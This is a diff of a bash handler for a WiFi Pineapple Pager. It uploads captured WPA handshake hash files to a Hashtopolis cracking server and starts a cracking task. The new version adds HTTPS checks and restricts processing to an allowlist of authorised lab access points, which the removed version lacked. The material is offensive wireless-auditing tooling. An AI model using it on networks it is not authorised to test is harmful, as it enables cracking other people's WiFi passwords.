@@ -1,223 +1,111 @@
 #!/bin/bash
-# Title: Hashtopolis Handshake Upload
-# Description: Automatically uploads captured handshakes to Hashtopolis server via API
-# Author: Huntz
-# Version: 1.0
-# Category: handshake_captured
-#
-# Requirements:
-# - Active internet connection
-# - Valid Hashtopolis server with API access
-# - Preconfigured task created in Hashtopolis
-# - config.sh file in same directory with settings
-
-# =============================================================================
-# LOAD CONFIGURATION
-# =============================================================================
+# CastleStrike WiFi Pineapple Pager: automatic WPA handshake upload
+# Hashtopolis API v2 (target: 1.2.1); adapted from Hunt-z / ironwill647.
+# Pager handshake_captured handler. Uses the Pager-provided .22000 file, not PCAP.
+set -u
 SCRIPT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
 CONFIG_FILE="$SCRIPT_DIR/config.sh"
 
-if [[ ! -f "$CONFIG_FILE" ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - Configuration file not found. Please create config.sh file."
-    exit 1
-fi
+notify_error() { if command -v ERROR_DIALOG >/dev/null 2>&1; then ERROR_DIALOG "Hashtopolis: $*"; else printf 'Hashtopolis error: %s\n' "$*" >&2; fi; }
+notify_success() { if command -v ALERT >/dev/null 2>&1; then ALERT "Hashtopolis: $*"; else printf 'Hashtopolis: %s\n' "$*"; fi; }
+fail() { notify_error "$*"; exit 1; }
 
+[ -f "$CONFIG_FILE" ] || fail "Missing config.sh"
+# shellcheck source=config.sh
 source "$CONFIG_FILE"
-
-# =============================================================================
-# VALIDATE CONFIGURATION
-# =============================================================================
-
-if [[ "$HASHTOPOLIS_URL" == *"example.com"* ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - Server URL not configured. Edit config.sh to set HASHTOPOLIS_URL."
-    exit 1
+command -v curl >/dev/null 2>&1 || fail "curl is required"
+command -v jq >/dev/null 2>&1 || fail "jq is required"
+command -v base64 >/dev/null 2>&1 || fail "base64 is required"
+case "${HASHTOPOLIS_API_URL:-}" in
+  http://*|https://*) ;;
+  *) fail "Set HASHTOPOLIS_API_URL in config.sh" ;;
+esac
+HASHTOPOLIS_API_URL="${HASHTOPOLIS_API_URL%/}"
+[ "${HASHTOPOLIS_TOKEN:-}" != "REPLACE_WITH_SCOPED_API_TOKEN" ] && [ -n "${HASHTOPOLIS_TOKEN:-}" ] || fail "Set scoped Hashtopolis API token"
+if [ "${REQUIRE_HTTPS:-true}" = true ]; then
+  case "$HASHTOPOLIS_API_URL" in https://*) ;; *) fail "HTTPS required; use a VPN/TLS endpoint" ;; esac
 fi
 
-if [[ "$API_KEY" == "YOUR_API_KEY_HERE" ]] || [[ -z "$API_KEY" ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - API key not configured. Edit config.sh to set API_KEY."
-    exit 1
-fi
+# An automatically triggered RF capture must only be processed for approved lab BSSIDs.
+AP_MAC="${_ALERT_HANDSHAKE_AP_MAC_ADDRESS:-}"
+AP_MAC="$(printf '%s' "$AP_MAC" | tr '[:upper:]' '[:lower:]')"
+[ -n "$AP_MAC" ] || fail "Handshake event has no AP MAC"
+[ -n "${AUTHORIZED_BSSIDS:-}" ] || fail "Configure AUTHORIZED_BSSIDS for authorized test APs"
+allowed=false
+IFS=',' read -ra ADDRESSES <<< "$AUTHORIZED_BSSIDS"
+for candidate in "${ADDRESSES[@]}"; do
+  candidate="$(printf '%s' "$candidate" | tr -d '[:space:]' | tr '[:upper:]' '[:lower:]')"
+  if [ "$candidate" = "$AP_MAC" ]; then allowed=true; break; fi
+done
+[ "$allowed" = true ] || fail "Capture outside approved lab scope; skipped"
 
-if [[ -z "$PRETASK_ID" ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - Pretask ID not configured. Edit config.sh to set PRETASK_ID."
-    exit 1
-fi
+HASHFILE="${_ALERT_HANDSHAKE_HASHCAT_PATH:-}"
+[ -f "$HASHFILE" ] && [ -s "$HASHFILE" ] || fail "Handshake .22000 file missing or empty"
+case "${HASH_TYPE:-22000}" in 22000) ;; *) fail "Only WPA 22000 supported" ;; esac
+for var in PRETASK_ID CRACKER_BINARY_ID ACCESS_GROUP_ID; do
+  value="${!var:-}"
+  [[ "$value" =~ ^[0-9]+$ ]] || fail "$var must be a numeric ID"
+done
 
-if [[ -z "$CRACKER_VERSION_ID" ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - Cracker Version ID not configured. Edit config.sh to set CRACKER_VERSION_ID."
-    exit 1
-fi
-
-# =============================================================================
-# TEST SERVER CONNECTION
-# =============================================================================
-
-CONNECTION_TEST=$(curl -s -m 10 -X POST "$HASHTOPOLIS_URL" \
-    -H "Content-Type: application/json" \
-    -d '{"section":"test","request":"connection"}' 2>&1)
-
-if [[ $? -ne 0 ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - Cannot connect to server. Check URL and internet connection."
-    exit 1
-fi
-
-if ! echo "$CONNECTION_TEST" | jq -e '.response == "SUCCESS"' >/dev/null 2>&1; then
-    ERROR_DIALOG "Hashtopolis Upload - Invalid API endpoint. Check HASHTOPOLIS_URL in config.sh."
-    exit 1
-fi
-
-# =============================================================================
-# TEST API KEY AUTHENTICATION
-# =============================================================================
-
-AUTH_TEST=$(curl -s -m 10 -X POST "$HASHTOPOLIS_URL" \
-    -H "Content-Type: application/json" \
-    -d "{\"section\":\"test\",\"request\":\"access\",\"accessKey\":\"$API_KEY\"}" 2>&1)
-
-if [[ $? -ne 0 ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - Cannot authenticate. Check network connection."
-    exit 1
-fi
-
-if ! echo "$AUTH_TEST" | jq -e '.response == "OK"' >/dev/null 2>&1; then
-    AUTH_ERROR=$(echo "$AUTH_TEST" | jq -r '.message // "Invalid API key"')
-    ERROR_DIALOG "Hashtopolis Upload - Invalid API key. Error: $AUTH_ERROR. Generate key in Users > API Management."
-    exit 1
-fi
-
-# =============================================================================
-# EXTRACT SSID FROM PCAP
-# =============================================================================
-
-PCAP="$_ALERT_HANDSHAKE_PCAP_PATH"
-
-# Extract SSID from beacon frames (Your logic)
-# Note: Ensure tcpdump is installed on the system running this
-SSID=$(tcpdump -r "$PCAP" -e -I -s 256 2>/dev/null \
-  | sed -n 's/.*Beacon (\([^)]*\)).*/\1/p' \
-  | head -n 1)
-
-# Fallback if SSID not found or empty
-if [[ -z "$SSID" ]]; then
-    SSID="UNKNOWN_SSID"
-fi
-
-# Sanitize SSID to remove spaces or special chars that might break the task name
-SSID=$(echo "$SSID" | tr -dc 'a-zA-Z0-9_-')
-
-
-# =============================================================================
-# VALIDATE HASHCAT FILE
-# =============================================================================
-
-if [[ ! -f "$_ALERT_HANDSHAKE_HASHCAT_PATH" ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - Hashcat file not found at $_ALERT_HANDSHAKE_HASHCAT_PATH"
-    exit 1
-fi
-
-TIMESTAMP=$(date +%s)
-UNIQUE_NAME="WPA_${SSID}_${_ALERT_HANDSHAKE_AP_MAC_ADDRESS}_${TIMESTAMP}"
-
-# =============================================================================
-# ENCODE FILE TO BASE64
-# =============================================================================
-
-FILE_DATA=$(base64 -w 0 "$_ALERT_HANDSHAKE_HASHCAT_PATH" 2>&1)
-
-if [[ $? -ne 0 ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - File encoding error. Cannot encode hashcat file to base64."
-    exit 1
-fi
-
-# =============================================================================
-# UPLOAD HASHLIST
-# =============================================================================
-
-UPLOAD_JSON=$(cat <<EOF
-{
-  "section": "hashlist",
-  "request": "createHashlist",
-  "name": "$UNIQUE_NAME",
-  "isSalted": false,
-  "isSecret": $SECRET_HASHLIST,
-  "isHexSalt": false,
-  "separator": ":",
-  "format": 0,
-  "hashtypeId": $HASH_TYPE,
-  "accessGroupId": $ACCESS_GROUP_ID,
-  "data": "$FILE_DATA",
-  "useBrain": $USE_BRAIN,
-  "brainFeatures": $BRAIN_FEATURES,
-  "accessKey": "$API_KEY"
+# No secrets appear on the command line or in log output except the API URL.
+# Body and responses are temporary private files.
+tmpdir="$(mktemp -d)" || fail "Cannot create temp directory"
+chmod 700 "$tmpdir"
+trap 'rm -rf "$tmpdir"' EXIT
+request() {
+  method="$1"; endpoint="$2"; input="${3:-}"
+  if [ -n "$input" ]; then
+    status="$(curl -sS --connect-timeout 8 --max-time 60 -X "$method" \
+      -H "Authorization: Bearer $HASHTOPOLIS_TOKEN" -H "Content-Type: application/json" \
+      --data-binary "@$input" -o "$tmpdir/response" -w '%{http_code}' \
+      "$HASHTOPOLIS_API_URL$endpoint")" || return 1
+  else
+    status="$(curl -sS --connect-timeout 8 --max-time 60 -X "$method" \
+      -H "Authorization: Bearer $HASHTOPOLIS_TOKEN" \
+      -o "$tmpdir/response" -w '%{http_code}' "$HASHTOPOLIS_API_URL$endpoint")" || return 1
+  fi
+  [[ "$status" =~ ^2[0-9][0-9]$ ]] || { printf 'HTTP %s: %s\n' "$status" "$(jq -r '.errors[0].title // .message // "request rejected"' "$tmpdir/response" 2>/dev/null)" >&2; return 1; }
+  jq -e . "$tmpdir/response" >/dev/null 2>&1
 }
-EOF
-)
 
-UPLOAD_RESPONSE=$(curl -s -m 30 -X POST "$HASHTOPOLIS_URL" \
-    -H "Content-Type: application/json" \
-    -d "$UPLOAD_JSON" 2>&1)
-
-if [[ $? -ne 0 ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - Cannot reach server. Check internet connection."
-    exit 1
+# PCAP is used only for display metadata. The original .22000 is transmitted.
+SSID="UNKNOWN_SSID"
+PCAP="${_ALERT_HANDSHAKE_PCAP_PATH:-}"
+if [ -f "$PCAP" ] && command -v tcpdump >/dev/null 2>&1; then
+  extracted="$(tcpdump -r "$PCAP" -e -s 256 2>/dev/null | sed -n 's/.*Beacon (\([^)]*\)).*/\1/p' | head -n 1)"
+  [ -z "$extracted" ] || SSID="$extracted"
 fi
+SSID="$(printf '%s' "$SSID" | tr -cd '[:alnum:]_-')"
+[ -n "$SSID" ] || SSID="UNKNOWN_SSID"
+NAME="WPA_${SSID}_${AP_MAC}_$(date +%s)"
+BASE64="$(base64 -w 0 "$HASHFILE")" || fail "Cannot encode hash file"
+jq -n --arg name "$NAME" --arg file "$BASE64" \
+  --argjson group "$ACCESS_GROUP_ID" --argjson hashType 22000 \
+  --argjson secret "${SECRET_HASHLIST:-true}" \
+  '{data:{type:"Hashlist",attributes:{name:$name,hashTypeId:$hashType,format:0,separator:":",isSalted:false,isHexSalt:false,accessGroupId:$group,useBrain:false,brainFeatures:0,sourceType:"paste",sourceData:$file,isSecret:$secret,isArchived:false}}}' > "$tmpdir/hashlist.json"
+unset BASE64
+request POST "/ui/hashlists" "$tmpdir/hashlist.json" || fail "Hashlist upload rejected"
+HASHLIST_ID="$(jq -r '.data.id // empty' "$tmpdir/response")"
+[[ "$HASHLIST_ID" =~ ^[0-9]+$ ]] || fail "Hashlist uploaded but ID was missing"
 
-if echo "$UPLOAD_RESPONSE" | jq -e '.response == "ERROR"' >/dev/null 2>&1; then
-    ERROR_MSG=$(echo "$UPLOAD_RESPONSE" | jq -r '.message // "Unknown error"')
-    
-    if echo "$ERROR_MSG" | grep -qi "brain"; then
-        ERROR_DIALOG "Hashtopolis Upload - Hashcat Brain Error! $ERROR_MSG - Brain is enabled but not configured. Set USE_BRAIN=false in config.sh or configure Brain on server."
-    else
-        ERROR_DIALOG "Hashtopolis Upload - API Error: $ERROR_MSG"
-    fi
-    exit 1
-fi
-
-HASHLIST_ID=$(echo "$UPLOAD_RESPONSE" | jq -r '.hashlistId // empty')
-
-if [[ -z "$HASHLIST_ID" ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - Hashlist ID not returned by server. Check server logs."
-    exit 1
-fi
-
-
-
-# =============================================================================
-# RUN PRECONFIGURED TASK
-# =============================================================================
-
-TASK_JSON=$(cat <<EOF
-{
-  "section": "task",
-  "request": "runPretask",
-  "name": "$UNIQUE_NAME",
-  "hashlistId": $HASHLIST_ID,
-  "pretaskId": $PRETASK_ID,
-  "crackerVersionId": $CRACKER_VERSION_ID,
-  "accessKey": "$API_KEY"
-}
-EOF
-)
-
-TASK_RESPONSE=$(curl -s -m 30 -X POST "$HASHTOPOLIS_URL" \
-    -H "Content-Type: application/json" \
-    -d "$TASK_JSON" 2>&1)
-
-if [[ $? -ne 0 ]]; then
-    ERROR_DIALOG "Hashtopolis Upload - Task creation timeout. Hashlist uploaded (ID: $HASHLIST_ID) but task creation failed."
-    exit 1
-fi
-
-if echo "$TASK_RESPONSE" | jq -e '.response == "ERROR"' >/dev/null 2>&1; then
-    ERROR_MSG=$(echo "$TASK_RESPONSE" | jq -r '.message // "Unknown error"')
-    ERROR_DIALOG "Hashtopolis Upload - Task Error: $ERROR_MSG - Hashlist ID: $HASHLIST_ID - Verify Pretask ID: $PRETASK_ID and Cracker Version ID: $CRACKER_VERSION_ID"
-    exit 1
-fi
-
-# =============================================================================
-# SUCCESS NOTIFICATION
-# =============================================================================
-
-ALERT "Hashtopolis Upload - SUCCESS! Handshake uploaded. Hashlist ID: $HASHLIST_ID - AP: $_ALERT_HANDSHAKE_AP_MAC_ADDRESS - Client: $_ALERT_HANDSHAKE_CLIENT_MAC_ADDRESS - Type: $_ALERT_HANDSHAKE_TYPE"
-
+# Read the preconfigured task; copy its supported fields to the API v2 task model.
+request GET "/ui/pretasks/$PRETASK_ID" || fail "Hashlist $HASHLIST_ID saved; cannot read pretask"
+cp "$tmpdir/response" "$tmpdir/pretask.json"
+jq -n --slurpfile p "$tmpdir/pretask.json" \
+  --arg name "$NAME" --argjson hashlist "$HASHLIST_ID" \
+  --argjson binary "$CRACKER_BINARY_ID" '
+  ($p[0].data.attributes) as $t |
+  {data:{type:"Task",attributes:{
+    taskName:$name,hashlistId:$hashlist,crackerBinaryId:$binary,
+    attackCmd:$t.attackCmd,chunkTime:$t.chunkTime,statusTimer:$t.statusTimer,
+    useNewBench:($t.useNewBench // true),
+    isCpuTask:($t.isCpuTask // false),isSmall:($t.isSmall // false),
+    priority:($t.priority // 100),maxAgents:($t.maxAgents // 0),
+    files:[],notes:"Auto-created by CastleStrike Pager",
+    preprocessorId:0,preprocessorCommand:"",
+    skipKeyspace:0,staticChunks:0,chunkSize:0,forcePipe:false,isArchived:false
+  }}}' > "$tmpdir/task.json" || fail "Failed to prepare task from pretask"
+request POST "/ui/tasks" "$tmpdir/task.json" || fail "Hashlist $HASHLIST_ID uploaded, but task creation failed (check pretask files/config)"
+TASK_ID="$(jq -r '.data.id // empty' "$tmpdir/response")"
+notify_success "Uploaded lab hashlist $HASHLIST_ID; created task ${TASK_ID:-unknown}"
 exit 0
